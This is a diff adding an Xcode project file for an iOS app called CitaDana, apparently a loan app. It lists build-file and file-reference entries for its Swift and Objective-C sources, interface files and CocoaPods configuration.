@@ -1,0 +1,1064 @@
+// !$*UTF8*$!
+{
+	archiveVersion = 1;
+	classes = {
+	};
+	objectVersion = 63;
+	objects = {
+
+/* Begin PBXBuildFile section */
+		5D2C2A718F4B09B24239D1BC /* Pods_CitaDana.framework in Frameworks */ = {isa = PBXBuildFile; fileRef = C8758F919BDF9021C16741D4 /* Pods_CitaDana.framework */; };
+		7D2E9A8C2E9FD98E007A988A /* TunaiSuperCardListView.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D2E9A8B2E9FD98E007A988A /* TunaiSuperCardListView.m */; };
+		7D2E9A8E2E9FDBA1007A988A /* TunaiSuperCardList.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D2E9A8D2E9FDBA1007A988A /* TunaiSuperCardList.swift */; };
+		7D2E9A902E9FDBA5007A988A /* TunaiSuperCardList.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D2E9A8F2E9FDBA5007A988A /* TunaiSuperCardList.xib */; };
+		7D6A1C562EB1B8DA00CA79A3 /* CitaCouponsPopView.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D6A1C552EB1B8DA00CA79A3 /* CitaCouponsPopView.m */; };
+		7D6A1C582EB1B90100CA79A3 /* CitaCouponsApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D6A1C572EB1B90100CA79A3 /* CitaCouponsApi.swift */; };
+		7D7948BF2EAB0E82008A77FA /* CitaEmergyUploadApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7948BE2EAB0E82008A77FA /* CitaEmergyUploadApi.swift */; };
+		7D7FC4BD2E86DD9800BC27EA /* AppDelegate.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4B02E86DD9800BC27EA /* AppDelegate.m */; };
+		7D7FC4BE2E86DD9800BC27EA /* main.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4B52E86DD9800BC27EA /* main.m */; };
+		7D7FC4C02E86DD9800BC27EA /* ViewController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4BB2E86DD9800BC27EA /* ViewController.m */; };
+		7D7FC4C12E86DD9800BC27EA /* Assets.xcassets in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC4B12E86DD9800BC27EA /* Assets.xcassets */; };
+		7D7FC4C32E86DD9800BC27EA /* LaunchScreen.storyboard in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC4B42E86DD9800BC27EA /* LaunchScreen.storyboard */; };
+		7D7FC4C42E86DD9800BC27EA /* Main.storyboard in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC4B72E86DD9800BC27EA /* Main.storyboard */; };
+		7D7FC4C72E86DE9300BC27EA /* CitaDanaLocTool.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4C62E86DE9300BC27EA /* CitaDanaLocTool.swift */; };
+		7D7FC5242E86DEB600BC27EA /* CItaDanaIdView.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC4EA2E86DEB600BC27EA /* CItaDanaIdView.xib */; };
+		7D7FC5252E86DEB600BC27EA /* CitaOrderMenView.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC51A2E86DEB600BC27EA /* CitaOrderMenView.xib */; };
+		7D7FC5262E86DEB600BC27EA /* CitaRecodrCellItem.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC51F2E86DEB600BC27EA /* CitaRecodrCellItem.xib */; };
+		7D7FC5272E86DEB600BC27EA /* CitaDasListItem.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC4F72E86DEB600BC27EA /* CitaDasListItem.xib */; };
+		7D7FC5282E86DEB600BC27EA /* CitaDetalController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC4FA2E86DEB600BC27EA /* CitaDetalController.xib */; };
+		7D7FC5292E86DEB600BC27EA /* CitaOrderListController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC5172E86DEB600BC27EA /* CitaOrderListController.xib */; };
+		7D7FC52A2E86DEB600BC27EA /* CDBaseViewController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC4D72E86DEB600BC27EA /* CDBaseViewController.xib */; };
+		7D7FC52B2E86DEB600BC27EA /* CitaDelViewController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC5072E86DEB600BC27EA /* CitaDelViewController.xib */; };
+		7D7FC52C2E86DEB600BC27EA /* CitaOrderViewController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC51D2E86DEB600BC27EA /* CitaOrderViewController.xib */; };
+		7D7FC52D2E86DEB600BC27EA /* CitaLoginageView.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC4E42E86DEB600BC27EA /* CitaLoginageView.xib */; };
+		7D7FC52E2E86DEB600BC27EA /* CitaDanaIdViewController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC4ED2E86DEB600BC27EA /* CitaDanaIdViewController.xib */; };
+		7D7FC52F2E86DEB600BC27EA /* CitaDansListView.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC4F42E86DEB600BC27EA /* CitaDansListView.xib */; };
+		7D7FC5302E86DEB600BC27EA /* CitaMineHeadView.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC50D2E86DEB600BC27EA /* CitaMineHeadView.xib */; };
+		7D7FC5312E86DEB600BC27EA /* CitaSetViewController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC5132E86DEB600BC27EA /* CitaSetViewController.xib */; };
+		7D7FC5322E86DEB600BC27EA /* CDNavigationViewController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC4DA2E86DEB600BC27EA /* CDNavigationViewController.xib */; };
+		7D7FC5332E86DEB600BC27EA /* CitaGuidePageView.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC4E12E86DEB600BC27EA /* CitaGuidePageView.xib */; };
+		7D7FC5342E86DEB600BC27EA /* CitaMineListCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC50F2E86DEB600BC27EA /* CitaMineListCell.xib */; };
+		7D7FC5352E86DEB600BC27EA /* CitaDanaIdGuideView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4E82E86DEB600BC27EA /* CitaDanaIdGuideView.swift */; };
+		7D7FC5362E86DEB600BC27EA /* CitaExitPopupView.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5092E86DEB600BC27EA /* CitaExitPopupView.m */; };
+		7D7FC5372E86DEB600BC27EA /* LCNetworkConfig.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4CF2E86DEB600BC27EA /* LCNetworkConfig.m */; };
+		7D7FC5382E86DEB600BC27EA /* CitaDetailApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4F82E86DEB600BC27EA /* CitaDetailApi.swift */; };
+		7D7FC5392E86DEB600BC27EA /* CitaOrderListController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5162E86DEB600BC27EA /* CitaOrderListController.m */; };
+		7D7FC53A2E86DEB600BC27EA /* CitaVozApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5042E86DEB600BC27EA /* CitaVozApi.swift */; };
+		7D7FC53B2E86DEB600BC27EA /* CitaDasListItem.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4F62E86DEB600BC27EA /* CitaDasListItem.m */; };
+		7D7FC53C2E86DEB600BC27EA /* CitaDanInApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5032E86DEB600BC27EA /* CitaDanInApi.swift */; };
+		7D7FC53D2E86DEB600BC27EA /* CitaDelViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5062E86DEB600BC27EA /* CitaDelViewController.swift */; };
+		7D7FC53E2E86DEB600BC27EA /* CitaDanaTool.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4DC2E86DEB600BC27EA /* CitaDanaTool.m */; };
+		7D7FC53F2E86DEB600BC27EA /* CitaMineHeadView.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC50C2E86DEB600BC27EA /* CitaMineHeadView.m */; };
+		7D7FC5402E86DEB600BC27EA /* CItaDanaIdView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4E92E86DEB600BC27EA /* CItaDanaIdView.swift */; };
+		7D7FC5412E86DEB600BC27EA /* CitaHomeApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4FC2E86DEB600BC27EA /* CitaHomeApi.swift */; };
+		7D7FC5422E86DEB600BC27EA /* LCBaseRequest.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4C92E86DEB600BC27EA /* LCBaseRequest.m */; };
+		7D7FC5432E86DEB600BC27EA /* LCRequestAccessory.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4D32E86DEB600BC27EA /* LCRequestAccessory.m */; };
+		7D7FC5442E86DEB600BC27EA /* CitaOrderMenView.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5192E86DEB600BC27EA /* CitaOrderMenView.m */; };
+		7D7FC5452E86DEB600BC27EA /* CitaGuidePageView.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4E02E86DEB600BC27EA /* CitaGuidePageView.m */; };
+		7D7FC5462E86DEB600BC27EA /* CitaDanaIdApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4E72E86DEB600BC27EA /* CitaDanaIdApi.swift */; };
+		7D7FC5472E86DEB600BC27EA /* CDBaseViewController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4D62E86DEB600BC27EA /* CDBaseViewController.m */; };
+		7D7FC5482E86DEB600BC27EA /* CitaHomeController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4FD2E86DEB600BC27EA /* CitaHomeController.swift */; };
+		7D7FC5492E86DEB600BC27EA /* CitaDansListView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4F32E86DEB600BC27EA /* CitaDansListView.swift */; };
+		7D7FC54A2E86DEB600BC27EA /* CitaRecodrCellItem.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC51E2E86DEB600BC27EA /* CitaRecodrCellItem.swift */; };
+		7D7FC54B2E86DEB600BC27EA /* CitaLoginageView.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4E32E86DEB600BC27EA /* CitaLoginageView.m */; };
+		7D7FC54C2E86DEB600BC27EA /* LCNetworkAgent.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4CD2E86DEB600BC27EA /* LCNetworkAgent.m */; };
+		7D7FC54D2E86DEB600BC27EA /* CitaGuideController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4DE2E86DEB600BC27EA /* CitaGuideController.swift */; };
+		7D7FC54E2E86DEB600BC27EA /* CitaDanaIdViewController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4EC2E86DEB600BC27EA /* CitaDanaIdViewController.m */; };
+		7D7FC54F2E86DEB600BC27EA /* CitaMainPageView.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4FF2E86DEB600BC27EA /* CitaMainPageView.m */; };
+		7D7FC5502E86DEB600BC27EA /* CitaToastView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5212E86DEB600BC27EA /* CitaToastView.swift */; };
+		7D7FC5512E86DEB600BC27EA /* CItaCodeApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5022E86DEB600BC27EA /* CItaCodeApi.swift */; };
+		7D7FC5522E86DEB600BC27EA /* CitaDanaUploadApi.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4F12E86DEB600BC27EA /* CitaDanaUploadApi.m */; };
+		7D7FC5532E86DEB600BC27EA /* CitaDetalController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4F92E86DEB600BC27EA /* CitaDetalController.swift */; };
+		7D7FC5542E86DEB600BC27EA /* CDNavigationViewController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4D92E86DEB600BC27EA /* CDNavigationViewController.m */; };
+		7D7FC5552E86DEB600BC27EA /* CitaEnterApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4FB2E86DEB600BC27EA /* CitaEnterApi.swift */; };
+		7D7FC5562E86DEB600BC27EA /* CitaMinePageController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5102E86DEB600BC27EA /* CitaMinePageController.swift */; };
+		7D7FC5572E86DEB600BC27EA /* CitaLoginController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC50A2E86DEB600BC27EA /* CitaLoginController.swift */; };
+		7D7FC5582E86DEB600BC27EA /* CitaDanaIdViewController+Data.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4EF2E86DEB600BC27EA /* CitaDanaIdViewController+Data.m */; };
+		7D7FC5592E86DEB600BC27EA /* CitaOrderViewController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC51C2E86DEB600BC27EA /* CitaOrderViewController.m */; };
+		7D7FC55A2E86DEB600BC27EA /* CitaTabController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4E52E86DEB600BC27EA /* CitaTabController.swift */; };
+		7D7FC55B2E86DEB600BC27EA /* CitaMineListCell.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC50E2E86DEB600BC27EA /* CitaMineListCell.swift */; };
+		7D7FC55C2E86DEB600BC27EA /* CitaMainTypesView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5002E86DEB600BC27EA /* CitaMainTypesView.swift */; };
+		7D7FC55D2E86DEB600BC27EA /* LCProcessFilter.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC4D12E86DEB600BC27EA /* LCProcessFilter.m */; };
+		7D7FC55E2E86DEB600BC27EA /* CitaSetViewController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5122E86DEB600BC27EA /* CitaSetViewController.m */; };
+		7D7FC5602E87758300BC27EA /* CitaDanaIdConfriView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC55F2E87758300BC27EA /* CitaDanaIdConfriView.swift */; };
+		7D7FC5632E87BCA600BC27EA /* CDCusInputView.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5622E87BCA600BC27EA /* CDCusInputView.m */; };
+		7D7FC5652E87BCAC00BC27EA /* CDCusInputView.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC5642E87BCAC00BC27EA /* CDCusInputView.xib */; };
+		7D7FC5672E87CB3800BC27EA /* CitaDatePopUpView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5662E87CB3800BC27EA /* CitaDatePopUpView.swift */; };
+		7D7FC5692E87D10B00BC27EA /* CitaDanaIdConfirApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5682E87D10B00BC27EA /* CitaDanaIdConfirApi.swift */; };
+		7D7FC56D2E87D8AF00BC27EA /* CDCusProgressController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC56C2E87D8AF00BC27EA /* CDCusProgressController.xib */; };
+		7D7FC56E2E87D8AF00BC27EA /* CDCusProgressController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC56B2E87D8AF00BC27EA /* CDCusProgressController.m */; };
+		7D7FC5702E87D97F00BC27EA /* LCProgressApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC56F2E87D97F00BC27EA /* LCProgressApi.swift */; };
+		7D7FC5722E87DD9B00BC27EA /* CitaNumsPopupView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5712E87DD9B00BC27EA /* CitaNumsPopupView.swift */; };
+		7D7FC5742E8812BD00BC27EA /* CitaAddressApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5732E8812BD00BC27EA /* CitaAddressApi.swift */; };
+		7D7FC5762E8815AD00BC27EA /* CitaWeiZhiPopupView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5752E8815AD00BC27EA /* CitaWeiZhiPopupView.swift */; };
+		7D7FC5782E881A6100BC27EA /* LCProgressNextApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5772E881A6100BC27EA /* LCProgressNextApi.swift */; };
+		7D7FC57C2E881D6B00BC27EA /* CitaCusEmergController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7D7FC57B2E881D6B00BC27EA /* CitaCusEmergController.xib */; };
+		7D7FC57D2E881D6B00BC27EA /* CitaCusEmergController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC57A2E881D6B00BC27EA /* CitaCusEmergController.m */; };
+		7D7FC57F2E881F1400BC27EA /* CitaEmergyApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC57E2E881F1400BC27EA /* CitaEmergyApi.swift */; };
+		7D7FC5812E881F2D00BC27EA /* CitaEmergyNextApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5802E881F2D00BC27EA /* CitaEmergyNextApi.swift */; };
+		7D7FC5832E88209000BC27EA /* CitaCusEmergView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7D7FC5822E88209000BC27EA /* CitaCusEmergView.swift */; };
+		7DE5A1162E89843800866ADD /* CitaDanaLoanApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DE5A1152E89843800866ADD /* CitaDanaLoanApi.swift */; };
+		7DE5A1182E8A0B4E00866ADD /* CitaOrdRecodApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DE5A1172E8A0B4E00866ADD /* CitaOrdRecodApi.swift */; };
+		7DE5A11A2E8A104C00866ADD /* CityEmptyView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DE5A1192E8A104C00866ADD /* CityEmptyView.swift */; };
+		7DE5A11C2E8A106100866ADD /* CityEmptyView.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7DE5A11B2E8A106100866ADD /* CityEmptyView.xib */; };
+		7DE5A4F52E8A201600866ADD /* CitaMineApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DE5A4F42E8A201600866ADD /* CitaMineApi.swift */; };
+		7DE5A4F72E8A258E00866ADD /* CitaExitApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DE5A4F62E8A258E00866ADD /* CitaExitApi.swift */; };
+		7DE5A4F92E8A25CB00866ADD /* CitaDelAccountApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DE5A4F82E8A25CB00866ADD /* CitaDelAccountApi.swift */; };
+		7DE5A6C72E8A2C3600866ADD /* CitaWebViewController.m in Sources */ = {isa = PBXBuildFile; fileRef = 7DE5A6C52E8A2C3600866ADD /* CitaWebViewController.m */; };
+		7DE5A6C82E8A2C3600866ADD /* CitaWebViewController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7DE5A6C62E8A2C3600866ADD /* CitaWebViewController.xib */; };
+		7DE5A8952E8AB5F100866ADD /* CitaLocationPermiss.m in Sources */ = {isa = PBXBuildFile; fileRef = 7DE5A8942E8AB5F100866ADD /* CitaLocationPermiss.m */; };
+		7DE5A8972E8AB90200866ADD /* CitaLocationApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DE5A8962E8AB90200866ADD /* CitaLocationApi.swift */; };
+		7DE5A89A2E8AD36200866ADD /* CitaDataPermiss.m in Sources */ = {isa = PBXBuildFile; fileRef = 7DE5A8992E8AD36200866ADD /* CitaDataPermiss.m */; };
+		7DE5AA2F2E8AD67300866ADD /* CItaGoogleApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DE5AA2E2E8AD67300866ADD /* CItaGoogleApi.swift */; };
+		7DE5AA312E8AD8A800866ADD /* CitaDanaDataUpload.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DE5AA302E8AD8A800866ADD /* CitaDanaDataUpload.swift */; };
+		7DE5ABB02E8ADD3D00866ADD /* CitaDanaBaseInfoApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DE5ABAF2E8ADD3D00866ADD /* CitaDanaBaseInfoApi.swift */; };
+		7DE5ABB32E8ADFD400866ADD /* CitaStartApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DE5ABB22E8ADFD400866ADD /* CitaStartApi.swift */; };
+		7DE5AD852E8B618F00866ADD /* CitaDanaEventApi.swift in Sources */ = {isa = PBXBuildFile; fileRef = 7DE5AD842E8B618F00866ADD /* CitaDanaEventApi.swift */; };
+		7DE5AE3A2E8BB74800866ADD /* CitaComPopupView.m in Sources */ = {isa = PBXBuildFile; fileRef = 7DE5AE392E8BB74800866ADD /* CitaComPopupView.m */; };
+/* End PBXBuildFile section */
+
+/* Begin PBXFileReference section */
+		39C4E6F7B2C6327B0E9BBFD3 /* Pods-CitaDana.debug.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-CitaDana.debug.xcconfig"; path = "Target Support Files/Pods-CitaDana/Pods-CitaDana.debug.xcconfig"; sourceTree = "<group>"; };
+		73E421FB25560B691BFF42D3 /* Pods-CitaDana.release.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-CitaDana.release.xcconfig"; path = "Target Support Files/Pods-CitaDana/Pods-CitaDana.release.xcconfig"; sourceTree = "<group>"; };
+		7D2E9A8A2E9FD98E007A988A /* TunaiSuperCardListView.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = TunaiSuperCardListView.h; sourceTree = "<group>"; };
+		7D2E9A8B2E9FD98E007A988A /* TunaiSuperCardListView.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = TunaiSuperCardListView.m; sourceTree = "<group>"; };
+		7D2E9A8D2E9FDBA1007A988A /* TunaiSuperCardList.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = TunaiSuperCardList.swift; sourceTree = "<group>"; };
+		7D2E9A8F2E9FDBA5007A988A /* TunaiSuperCardList.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = TunaiSuperCardList.xib; sourceTree = "<group>"; };
+		7D6A1C542EB1B8DA00CA79A3 /* CitaCouponsPopView.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = CitaCouponsPopView.h; sourceTree = "<group>"; };
+		7D6A1C552EB1B8DA00CA79A3 /* CitaCouponsPopView.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = CitaCouponsPopView.m; sourceTree = "<group>"; };
+		7D6A1C572EB1B90100CA79A3 /* CitaCouponsApi.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = CitaCouponsApi.swift; sourceTree = "<group>"; };
+		7D7948BE2EAB0E82008A77FA /* CitaEmergyUploadApi.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = CitaEmergyUploadApi.swift; sourceTree = "<group>"; };
+		7D7FC47D2E86DD6E00BC27EA /* CitaDana.app */ = {isa = PBXFileReference; explicitFileType = wrapper.application; includeInIndex = 0; path = CitaDana.app; sourceTree = BUILT_PRODUCTS_DIR; };
+		7D7FC4AF2E86DD9800BC27EA /* AppDelegate.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = AppDelegate.h; sourceTree = "<group>"; };
+		7D7FC4B02E86DD9800BC27EA /* AppDelegate.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = AppDelegate.m; sourceTree = "<group>"; };
+		7D7FC4B12E86DD9800BC27EA /* Assets.xcassets */ = {isa = PBXFileReference; lastKnownFileType = folder.assetcatalog; path = Assets.xcassets; sourceTree = "<group>"; };
+		7D7FC4B22E86DD9800BC27EA /* Info.plist */ = {isa = PBXFileReference; lastKnownFileType = text.plist.xml; path = Info.plist; sourceTree = "<group>"; };
+		7D7FC4B32E86DD9800BC27EA /* Base */ = {isa = PBXFileReference; lastKnownFileType = file.storyboard; name = Base; path = Base.lproj/LaunchScreen.storyboard; sourceTree = "<group>"; };
+		7D7FC4B52E86DD9800BC27EA /* main.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = main.m; sourceTree = "<group>"; };
+		7D7FC4B62E86DD9800BC27EA /* Base */ = {isa = PBXFileReference; lastKnownFileType = file.storyboard; name = Base; path = Base.lproj/Main.storyboard; sourceTree = "<group>"; };
+		7D7FC4BA2E86DD9800BC27EA /* ViewController.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = ViewController.h; sourceTree = "<group>"; };
+		7D7FC4BB2E86DD9800BC27EA /* ViewController.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = ViewController.m; sourceTree = "<group>"; };
+		7D7FC4C52E86DE9300BC27EA /* CitaDana-Bridging-Header.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = "CitaDana-Bridging-Header.h"; sourceTree = "<group>"; };
+		7D7FC4C62E86DE9300BC27EA /* CitaDanaLocTool.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = CitaDanaLocTool.swift; sourceTree = "<group>"; };
+		7D7FC4C82E86DEB600BC27EA /* LCBaseRequest.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = LCBaseRequest.h; sourceTree = "<group>"; };
+		7D7FC4C92E86DEB600BC27EA /* LCBaseRequest.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = LCBaseRequest.m; sourceTree = "<group>"; };
+		7D7FC4CA2E86DEB600BC27EA /* LCBaseRequest+Internal.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = "LCBaseRequest+Internal.h"; sourceTree = "<group>"; };
+		7D7FC4CC2E86DEB600BC27EA /* LCNetworkAgent.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = LCNetworkAgent.h; sourceTree = "<group>"; };
+		7D7FC4CD2E86DEB600BC27EA /* LCNetworkAgent.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = LCNetworkAgent.m; sourceTree = "<group>"; };
+		7D7FC4CE2E86DEB600BC27EA /* LCNetworkConfig.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = LCNetworkConfig.h; sourceTree = "<group>"; };
+		7D7FC4CF2E86DEB600BC27EA /* LCNetworkConfig.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = LCNetworkConfig.m; sourceTree = "<group>"; };
+		7D7FC4D02E86DEB600BC27EA /* LCProcessFilter.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = LCProcessFilter.h; sourceTree = "<group>"; };
+		7D7FC4D12E86DEB600BC27EA /* LCProcessFilter.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = LCProcessFilter.m; sourceTree = "<group>"; };
+		7D7FC4D22E86DEB600BC27EA /* LCRequestAccessory.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = LCRequestAccessory.h; sourceTree = "<group>"; };
+		7D7FC4D32E86DEB600BC27EA /* LCRequestAccessory.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = LCRequestAccessory.m; sourceTree = "<group>"; };
+		7D7FC4D52E86DEB600BC27EA /* CDBaseViewController.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = CDBaseViewController.h; sourceTree = "<group>"; };
+		7D7FC4D62E86DEB600BC27EA /* CDBaseViewController.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = CDBaseViewController.m; sourceTree = "<group>"; };
+		7D7FC4D72E86DEB600BC27EA /* CDBaseViewController.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = CDBaseViewController.xib; sourceTree = "<group>"; };
+		7D7FC4D82E86DEB600BC27EA /* CDNavigationViewController.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = CDNavigationViewController.h; sourceTree = "<group>"; };
+		7D7FC4D92E86DEB600BC27EA /* CDNavigationViewController.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = CDNavigationViewController.m; sourceTree = "<group>"; };
+		7D7FC4DA2E86DEB600BC27EA /* CDNavigationViewController.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = CDNavigationViewController.xib; sourceTree = "<group>"; };
+		7D7FC4DB2E86DEB600BC27EA /* CitaDanaTool.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = CitaDanaTool.h; sourceTree = "<group>"; };
+		7D7FC4DC2E86DEB600BC27EA /* CitaDanaTool.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = CitaDanaTool.m; sourceTree = "<group>"; };
+		7D7FC4DE2E86DEB600BC27EA /* CitaGuideController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = CitaGuideController.swift; sourceTree = "<group>"; };
+		7D7FC4DF2E86DEB600BC27EA /* CitaGuidePageView.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = CitaGuidePageView.h; sourceTree = "<group>"; };
+		7D7FC4E02E86DEB600BC27EA /* CitaGuidePageView.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = CitaGuidePageView.m; sourceTree = "<group>"; };
+		7D7FC4E12E86DEB600BC27EA /* CitaGuidePageView.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = CitaGuidePageView.xib; sourceTree = "<group>"; };
